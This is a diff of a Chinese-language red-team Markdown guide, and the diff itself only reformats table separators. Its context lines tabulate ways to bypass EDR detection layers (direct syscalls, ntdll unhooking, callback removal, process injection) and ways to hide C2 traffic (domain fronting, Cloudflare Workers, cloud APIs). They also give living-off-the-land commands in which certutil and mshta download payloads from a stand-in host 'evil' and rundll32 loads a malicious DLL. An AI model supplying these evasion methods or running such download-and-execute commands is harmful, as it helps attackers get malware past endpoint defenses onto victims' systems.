@@ -8,7 +8,7 @@
 ## 检测层与对应绕过
 
 | 检测层 | EDR 做什么 | 绕过思路 |
-| --------|-----------|---------|
+| -------- | ----------- | --------- |
 | 静态签名 | 匹配已知恶意文件 hash/特征 | 自定义编译、加密 payload、修改特征 |
 | 用户态 Hook | Hook ntdll.dll 监控 API 调用 | 直接系统调用 / Unhooking / 自带 ntdll |
 | 内核回调 | 注册进程/线程/镜像加载回调 | 回调移除（需要驱动）/ 合法进程注入 |
@@ -80,7 +80,7 @@
 ## C2 流量隐蔽
 
 | 技术 | 原理 | 检测难度 |
-| ------|------|---------|
+| ------ | ------ | --------- |
 | 域前置 | HTTPS 请求的 SNI 和 Host 头不同 | 高 |
 | Cloudflare Workers | 通过 CF 中转，看起来是正常 HTTPS | 高 |
 | Azure/AWS 合法服务 | 利用云服务 API 做 C2 通道 | 极高 |
@@ -95,7 +95,7 @@
 利用系统自带的合法程序执行恶意操作：
 
 | 程序 | 用途 | 命令示例 |
-|------|------|---------|
+| ------ | ------ | --------- |
 | certutil | 下载文件 | `certutil -urlcache -split -f http://evil/payload.exe` |
 | mshta | 执行 HTA | `mshta http://evil/payload.hta` |
 | rundll32 | 加载 DLL | `rundll32 evil.dll,EntryPoint` |
